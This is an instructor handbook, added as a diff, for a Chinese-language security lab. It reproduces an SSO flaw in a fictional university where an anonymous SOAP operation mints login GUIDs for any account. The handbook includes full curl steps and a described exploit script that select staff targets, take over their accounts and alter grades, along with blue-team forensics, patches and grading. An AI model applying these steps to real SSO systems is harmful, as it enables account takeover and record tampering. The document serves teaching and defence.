@@ -1,0 +1,315 @@
+# 講師手冊
+
+本手冊含完整解答，請勿發給學員。學員只需要 `docs/student-handout.md`、Lab 網址與學生帳號密碼。
+
+## 教學目標
+
+學員完成本 Lab 後能夠：
+
+1. 從瀏覽器流量看懂一套「入口網站簽發一次性識別碼、子系統反查身分」的 SSO 交接流程。
+2. 從 WSDL 與服務說明頁找出 Web Service 的授權缺口：同一個服務裡，只有一個 operation 沒有要求 `AuthHeader`。
+3. 理解「簽發端缺認證」加上「消費端盲信映射表」為什麼會組成預認證帳號接管，以及只修其中一端為什麼不夠。
+4. 利用公開資訊（人員名錄、帳號命名規則）挑出高價值目標。
+5. 從 SSO 稽核紀錄、Web Service 呼叫紀錄、教務系統登入紀錄與反向代理存取紀錄重建攻擊時間軸。
+6. 寫出可重現、證據完整、根因與修補對應清楚的漏洞報告。
+
+## 對應的真實案例
+
+本 Lab 依講師在授權測試中實際發現的漏洞重建，校名、網域、帳號、IP 全部換成虛構資料。保留的技術細節如下：
+
+| 真實環境 | Lab |
+|---|---|
+| `SSOGUID.asmx` 的 `GetGUIDValue(strUserId)` 匿名可呼叫，任意帳號都能寫入 GUID 對應 | 相同，SOAP 1.1／1.2 皆可 |
+| 教務系統 `Login.aspx?GUID=` 只要反查得到帳號就簽發 `.ASPXAUTH` | `/NCLU/Login.aspx?GUID=`，行為相同 |
+| 格式錯誤回 `alert('GUID資料型態錯誤!')`，查無回 `alert('Timeout Error!')`，兩者都不設 cookie | 相同 |
+| 成功時回 200、設 `ASP.NET_SessionId` 與 30 分鐘的 `.ASPXAUTH`（256 hex）、內嵌 `top.location.href = 'MainFrame.aspx';` | 相同 |
+| 教職員帳號為姓氏拼音全拼加名字字首，官網可查到 | 威妥瑪拼音，官網「行政單位」人員表有 Email |
+| ASP.NET WebForms、IIS 10、frameset 介面 | 外觀與標頭模仿 WebForms／IIS，實作為 Flask |
+| 同一信任模型影響多個子系統 | Lab 只實作教務系統，入口網站上其他系統顯示「維護中」 |
+
+刻意沒有重建的部分：真實環境中尚未驗證的後續利用面（例如檔案上傳）。Lab 的 `utility/DownloadFile.aspx` 只提供登入後下載課程大綱，沒有可利用的漏洞。
+
+## 環境部署
+
+### 需求
+
+- Docker Engine 24 以上、Docker Compose v2
+- 2 CPU、2 GB 記憶體、約 3 GB 磁碟
+- 主機的 80、443 埠（可在 `.env` 改）
+
+### 啟動
+
+```bash
+docker compose up -d --build   # 第一次約 2–3 分鐘
+sudo scripts/hosts.sh          # 把四個主機名指到 127.0.0.1
+scripts/credentials.sh         # 查看學生帳號、藍隊帳號的密碼與三面旗標
+```
+
+`docker compose ps -a` 中 `seed` 顯示 `Exited (0)`、其餘服務 `running` 即完成。
+
+密碼與旗標在第一次啟動時隨機產生，保存在密鑰 volume，重新啟動不會變。要指定固定值（例如每學期沿用同一組），把 `.env.example` 複製成 `.env` 後填入。
+
+Lab 的 HTTPS 憑證由 Caddy 內部 CA 簽發。學員從 `http://ca.nclu.edu.test/root.crt` 下載根憑證匯入瀏覽器或 Burp；這個網址只提供公開憑證，不含私鑰。講師也可以用 `scripts/export-ca.sh` 匯出檔案再發放。
+
+### 教室部署方式
+
+| 方式 | 作法 | 注意 |
+|---|---|---|
+| 每人一套（建議） | 學員在自己電腦執行上面的指令 | 互不干擾，可以放心改成績 |
+| 全班共用一套 | `.env` 設 `LAB_BIND=0.0.0.0`，學員執行 `sudo scripts/hosts.sh <講師主機 IP>` | 成績、Session、紀錄是共用的，學員彼此看得到對方的操作結果；課前與課後執行 `scripts/reset.sh` |
+
+共用時已有的保護：`b11305018`、`b11305027`、`hsiehml` 不會因密碼錯誤被鎖定，也不能自行改密碼；`lab.*` 系統參數無法修改；目標帳號的教務權限被移除時，`docker compose up -d` 會補回。
+
+### 攻擊端工作站
+
+```bash
+docker compose --profile tools run --rm toolbox
+```
+
+工作站在 `edge` 網路上，只能經過反向代理連到三個網站，連不到資料庫與服務容器。工作目錄 `/workspace` 對應 repo 的 `workspace/`。
+
+### 重置
+
+```bash
+scripts/reset.sh
+```
+
+會刪除所有資料（成績異動、紀錄、密鑰、CA），重新產生一模一樣的學校資料。CA 也會重新產生，學員要重新匯入憑證。
+
+## 系統與帳號
+
+| 主機 | 用途 | 技術外觀 |
+|---|---|---|
+| `www.nclu.edu.test` | 學校官網、行政單位人員名錄、計網中心文件 | Apache |
+| `sso.nclu.edu.test` | 校務單一入口、`/SSOWS/SSOGUID.asmx`、SSO 管理後台 `/Admin/` | IIS 10、ASP.NET 4 |
+| `acade.nclu.edu.test` | 教務系統 `/NCLU/` | IIS 10、ASP.NET WebForms |
+
+| 帳號 | 身分 | 教務系統角色 | 用途 |
+|---|---|---|---|
+| `b11305018` | 資工三學生 洪建中 | 學生 | 發給學員 |
+| `b11305027` | 資工三學生 | 學生 | 第二個學生帳號，測試學生之間的授權 |
+| `hsiehml` | 計網中心資訊安全組 謝明倫 | 一般教職員 | 藍隊；SSO 管理後台 |
+| `linyt` | 註冊組 林雅婷 | 註冊組（成績） | 目標 |
+| `wangsf` | 註冊組組長 王淑芬 | 註冊組（成績） | 目標 |
+| `chenyh` | 計網中心系統發展組 陳彥宏 | 系統管理 | 目標 |
+| `huangcm`、`wups` | 課務組 | 課務組 | 次要目標 |
+| `chiangkh` 等 | 總務處等行政人員 | 一般教職員 | 可取得 STAFF 公告旗標 |
+| 各系教師 | 教師 | 教師（成績登錄） | 可竄改自己授課的成績 |
+
+`b11305018`、`b11305027`、`hsiehml` 的密碼用 `scripts/credentials.sh` 查看，其他帳號的密碼在 seed 時隨機產生，不會輸出。
+
+## 解題流程
+
+### 1. 偵察官網
+
+- `https://www.nclu.edu.test/units/` → 行政單位 → 教務處註冊組：林雅婷的業務職掌是「學生成績登錄與管理、成績更正」，Email `linyt@nclu.edu.test`。
+- 計算機與網路中心系統發展組：陳彥宏負責「教務系統帳號權限管理、校園單一登入（SSO）子系統介接」，Email `chenyh@nclu.edu.test`。
+- 計網中心的文件 `https://www.nclu.edu.test/docs/sso-integration` 是給委外廠商的介接說明，寫出了 `SSOGUID.asmx` 的位址、四個方法、GUID 流程與帳號格式。
+- `https://www.nclu.edu.test/docs/account`：Email 前綴就是全校統一帳號。
+
+### 2. 觀察合法流程
+
+用 `b11305018` 登入 `https://sso.nclu.edu.test/Portal/Login.aspx`，點「教務系統」，在 Burp 會看到：
+
+```
+GET /Portal/Launch.aspx?sys=ACADE        → 302 Location: https://acade.nclu.edu.test:443/NCLU/Login.aspx?GUID=3f0c…
+GET /NCLU/Login.aspx?GUID=3f0c…          → 200 Set-Cookie: .ASPXAUTH=…；body: top.location.href = 'MainFrame.aspx'
+```
+
+學員要注意兩件事：GUID 是瀏覽器帶過去的，教務系統只拿到一個 GUID；GUID 是入口網站在伺服器端產生的，瀏覽器看不到產生的過程。
+
+### 3. 找到 Web Service
+
+三條路都通：
+
+- 官網的介接文件直接寫了位址。
+- `https://sso.nclu.edu.test/robots.txt` 有 `Disallow: /SSOWS/`。
+- 目錄掃描找到 `/SSOWS/`（回 403），再試 `.asmx` 常見命名。
+
+### 4. 讀 WSDL
+
+`https://sso.nclu.edu.test/SSOWS/SSOGUID.asmx?WSDL` 的 `SSOGUIDSoap` binding 中，`AuthenticateUser`、`GetUserIdByGUID`、`GetUserProfile` 都宣告了：
+
+```xml
+<soap:header message="tns:GetUserIdByGUIDAuthHeader" part="AuthHeader" use="literal" />
+```
+
+只有 `GetGUIDValue` 與 `HelloWorld` 沒有。服務說明頁 `?op=GetGUIDValue` 也可以看到範例請求沒有 `soap:Header`。
+
+### 5. 匿名鑄造 GUID
+
+```bash
+curl -s https://sso.nclu.edu.test/SSOWS/SSOGUID.asmx \
+  -H 'Content-Type: text/xml; charset=utf-8' \
+  -H 'SOAPAction: "http://tempuri.org/GetGUIDValue"' \
+  --data-binary '<?xml version="1.0" encoding="utf-8"?>
+<soap:Envelope xmlns:soap="http://schemas.xmlsoap.org/soap/envelope/">
+  <soap:Body><GetGUIDValue xmlns="http://tempuri.org/"><strUserId>linyt</strUserId></GetGUIDValue></soap:Body>
+</soap:Envelope>'
+```
+
+回應：
+
+```xml
+<GetGUIDValueResponse xmlns="http://tempuri.org/"><GetGUIDValueResult>5698efb0-9437-43bc-8434-e27640403df6</GetGUIDValueResult></GetGUIDValueResponse>
+```
+
+`GetUserIdByGUID` 需要 `AuthHeader`，學員如果試著匿名呼叫會拿到 `Unauthorized client.`，這是正常的，可以用來討論「同一個服務授權不一致」。
+
+### 6. 帶 GUID 進入教務系統
+
+```bash
+curl -s -D - -c cookies.txt "https://acade.nclu.edu.test/NCLU/Login.aspx?GUID=5698efb0-9437-43bc-8434-e27640403df6"
+```
+
+回 200，設定 `.ASPXAUTH`，body 含 `top.location.href = 'MainFrame.aspx';`。瀏覽器做法：直接把網址貼到網址列即可登入。
+
+GUID 預設 120 秒有效（`GUID_TTL_SECONDS`），可以重複使用。
+
+### 7. 旗標
+
+| 旗標 | 位置 | 需要的身分 |
+|---|---|---|
+| `FLAG_STAFF_ANN` | 公告事項 → 置頂的「教務系統帳號權限年度清查」 | 任一教職員（學生看不到） |
+| `FLAG_REG` | 成績更正紀錄，第 7 筆的備註 | 註冊組（`linyt`、`wangsf`） |
+| `FLAG_SYS` | 系統參數 → `lab.flag` | 系統管理（`chenyh`） |
+
+旗標值用 `scripts/credentials.sh` 查看。
+
+### 8. 進階觀察
+
+- 帳號枚舉：對不存在的帳號鑄造 GUID 後登入，會得到 `alert('查無使用者資料!')`，與存在的帳號回應不同。
+- 隨機猜 GUID 不可行：合法格式的隨機值一律回 `Timeout Error!`，GUID 空間是 122 bit。
+- 影響展示：以 `linyt` 身分在「成績維護」修改任一學生成績，系統會以 `linyt` 的名義寫入成績更正紀錄。這是報告中「最壞後果」的證據，也說明稽核紀錄裡的操作者可能不是本人。
+
+### 解題腳本
+
+```bash
+solutions/run.sh                 # 自動挑目標
+solutions/run.sh --user wangsf   # 指定帳號
+```
+
+`exploit.py` 會從官網名錄挑出業務職掌含「成績」「教務系統」「權限」的帳號、逐一鑄造 GUID、登入教務系統，再只用 GET 走過選單收集旗標。`exploit.sh` 是兩個請求的最小 PoC。`solutions/run.sh` 以唯讀方式把 `solutions/` 掛進工作站，不會在學員看得到的 `workspace/` 留下檔案。
+
+## 提示卡
+
+依進度分階段發放。
+
+| 階段 | 提示 |
+|---|---|
+| 1 | 用你的學生帳號從校務單一入口點進教務系統，把每一個請求都記下來。教務系統怎麼知道你是誰？ |
+| 2 | 學校給委外廠商看的介接文件常常放在官網上。也看看 SSO 主機的 `robots.txt`。 |
+| 3 | 打開 WSDL，比較每個 operation 的 binding。哪一個跟其他的不一樣？ |
+| 4 | 你要的是有權限的教職員帳號。官網的「行政單位」寫了每個人負責什麼。 |
+
+## 藍隊演練
+
+### 情境
+
+註冊組反映：某學生的成績在系統上被修改，但成績更正紀錄上的承辦人林雅婷表示她沒有做過。資訊安全組（`hsiehml`）要調查發生了什麼事。
+
+講師（或紅隊學員）先執行一次攻擊，並以 `linyt` 身分修改一筆成績，再讓藍隊學員開始調查。
+
+### 資料來源
+
+| 來源 | 位置 | 可以看到 |
+|---|---|---|
+| SSO 管理後台總覽 | `https://sso.nclu.edu.test/Admin/Default.aspx`（`hsiehml` 登入） | 最近由 Web Service 簽發的 GUID |
+| GUID 簽發紀錄 | `/Admin/GuidLog.aspx?issuer=WS` | 簽發方式（PORTAL／WS）、來源 IP、校內外分類、帳號、是否已使用 |
+| Web Service 呼叫紀錄 | `/Admin/WsLog.aspx` | 每次 SOAP 呼叫的 operation、ClientId（匿名為空）、參數、User-Agent |
+| Portal 登入紀錄 | `/Admin/LoginLog.aspx` | `linyt` 當天有沒有登入入口網站 |
+| 教務系統登入紀錄 | 教務系統 → 系統管理 → 登入紀錄（需 `chenyh`，可由講師提供截圖或 SQL 結果） | 以 GUID 登入的時間、GUID 前 8 碼、來源 IP |
+| 反向代理存取紀錄 | `docker compose logs proxy`（JSON） | 完整的請求時間、路徑、來源 IP、User-Agent |
+
+### 參考答案
+
+兩個後台都只顯示 GUID 前 8 碼，避免管理畫面變成可以重放的登入憑證來源；比對時用前 8 碼即可。
+
+正常的 GUID 全部是 `issuer=PORTAL`，而且同一個帳號在 Portal 登入紀錄裡先有一筆成功登入。攻擊留下的特徵：
+
+1. `sso_guid` 出現 `issuer=WS`、來源 IP 分類為「校外」、帳號是 `linyt`。
+2. 同一時間 `ws_audit` 有一筆 `GetGUIDValue`，`client_id` 為空，User-Agent 是 `curl/…` 或 `python-requests/…`。
+3. 數秒到數十秒後，教務系統 `login_log` 有一筆 `method=GUID`、帳號 `linyt`、GUID 前 8 碼與第 1 點相同，來源 IP 與第 1 點相同。
+4. Portal 登入紀錄裡，`linyt` 在這段時間沒有任何登入。
+5. 之後 `grade_corrections` 出現 `operator=linyt` 的紀錄。
+
+講師可以直接用 SQL 驗證：
+
+```bash
+docker compose exec db psql -U postgres -d idm -c \
+  "select created_at, guid, user_id, issuer, client_ip, user_agent, consumed_at from sso_guid where issuer='WS' order by created_at"
+docker compose exec db psql -U postgres -d idm -c \
+  "select ts, client_ip, operation, client_id, params, result from ws_audit where operation='GetGUIDValue' order by ts"
+docker compose exec db psql -U postgres -d acade -c \
+  "select ts, user_id, method, guid, client_ip, success, reason from login_log where ts > now() - interval '1 day' order by ts"
+```
+
+### 預期的處置建議
+
+- 立即：在反向代理阻擋外部對 `/SSOWS/` 的存取（在 SSO 停用 `linyt` 帳號擋不住：漏洞模式下教務系統不檢查 SSO 帳號狀態，GetGUIDValue 也照樣簽發）；撤銷 `linyt`、`chenyh` 等受影響帳號在教務系統的所有 Session（系統管理 → Session 管理）；還原被竄改的成績。
+- 短期：輪替教務系統的票據金鑰，讓所有既有的 `.ASPXAUTH` 失效；回溯所有 `issuer=WS` 的 GUID 與對應的登入。
+- 長期：見下一節的修補模式。
+
+## 修補模式
+
+```bash
+LAB_MODE=patched docker compose up -d
+```
+
+（或在 `.env` 設 `LAB_MODE=patched`。）修補模式一次套用兩端的修補：
+
+| 位置 | 修補內容 |
+|---|---|
+| `GetGUIDValue` | 必須帶 `AuthHeader`，ClientId 要有 `GetGUIDValue` 權限（只有 `PORTAL`），來源 IP 要在該 Client 允許的網段（校內伺服器網段）；帳號必須存在且未停用 |
+| `GetUserIdByGUID` | 只接受入口網站簽發（`issuer=PORTAL`）、對象相符（`audience=ACADE`）、30 秒內、未使用過的 GUID；查詢成功時以單一 SQL 原子標記為已使用 |
+| 教務系統 | 反查時帶 `strAudience=ACADE` |
+
+驗證：
+
+```bash
+solutions/run.sh --user linyt
+# [2] 匿名呼叫 GetGUIDValue(strUserId=linyt)
+#     鑄造失敗：HTTP 500，Unauthorized client.
+tests/run.sh patched   # 18/18 通過
+```
+
+合法流程仍然正常；同一個 GUID 第二次使用會得到 `Timeout Error!`。
+
+講解重點：兩端各自修補都能擋下這次攻擊，但只修簽發端的話，任何拿到 `PORTAL` 憑證或能從校內網段呼叫的人仍然可以替任何人簽發 GUID；只修消費端的話，攻擊者鑄造的 GUID 因 `issuer=WS` 被拒，但其他沒有修的子系統仍然中招。原始案例有六個子系統共用同一個信任模型，所以修補要從 SSO 端開始，再逐一更新子系統。
+
+更好的長期作法是改用有簽章的標準協定（SAML 2.0 或 OpenID Connect），讓子系統驗證身分提供者的簽章，而不是查一張任何人都寫得進去的對應表。
+
+## 討論題
+
+1. 介接文件寫 `GetGUIDValue`「入口網站使用」。開發者為什麼會覺得不需要驗證呼叫端？「只有我們自己的程式會呼叫」這個假設在哪裡失效？
+2. WSDL 與 `?op=` 說明頁該不該對外開放？關掉它們算不算修補？
+3. 教務系統的錯誤訊息洩漏了什麼？`查無使用者資料!` 和 `Timeout Error!` 應該合併嗎？
+4. 人員名錄公開 Email 是學校的正常需求。在這個案例裡，帳號可預測要負多少責任？
+5. 攻擊者用 `linyt` 身分改成績後，成績更正紀錄上的承辦人是 `linyt`。這對事後究責有什麼影響？系統應該多記錄什麼？
+6. 如果 GUID 改成一次性、10 秒有效，攻擊還成立嗎？為什麼這不是根本解？
+7. 藍隊在 SSO 停用 `linyt` 帳號後，攻擊者仍然能以 `linyt` 身分進入教務系統。子系統應該在什麼時間點向身分提供者確認帳號狀態？
+
+## 評分建議
+
+| 項目 | 配分 | 標準 |
+|---|---|---|
+| 取得 `FLAG_STAFF_ANN` | 15 | — |
+| 取得 `FLAG_REG` | 15 | — |
+| 取得 `FLAG_SYS` | 10 | — |
+| 重現步驟 | 20 | 第三者照著做可以成功；含完整請求與回應 |
+| 根因分析 | 20 | 分別指出簽發端缺認證、消費端盲信、帳號可預測，並說明三者如何串起來 |
+| 修補建議 | 15 | 每個根因有對應修補；含緊急應變（阻擋、撤銷 Session、輪替金鑰、回溯紀錄） |
+| 測試規範 | 5 | 沒有暴力破解、沒有破壞資料、改過的成績有還原並說明 |
+
+## 疑難排解
+
+| 狀況 | 處理 |
+|---|---|
+| 瀏覽器出現憑證警告 | 匯入 `http://ca.nclu.edu.test/root.crt`；`scripts/reset.sh` 後 CA 會重新產生，要重新匯入 |
+| 80 或 443 被占用 | `.env` 改 `LAB_HTTPS_PORT=8443`、`LAB_HTTP_PORT=8080`，網址要帶埠號 |
+| `seed` 顯示 `半初始化狀態` | `docker compose down -v` 後重新 `up` |
+| 帳號被鎖 | 以 `hsiehml` 登入 SSO 管理後台 → 帳號 → 解除鎖定。發給學員與藍隊的三個帳號不會被鎖 |
+| 忘記密碼或旗標 | `scripts/credentials.sh` |
+| 確認環境正常 | `tests/run.sh vulnerable` 應顯示 24/24 通過 |
+| 教務系統一直跳 `Timeout Error!` | GUID 已過期（預設 120 秒），重新鑄造 |
+| 學員之間互相干擾 | 改成每人一套，或課後 `scripts/reset.sh` |
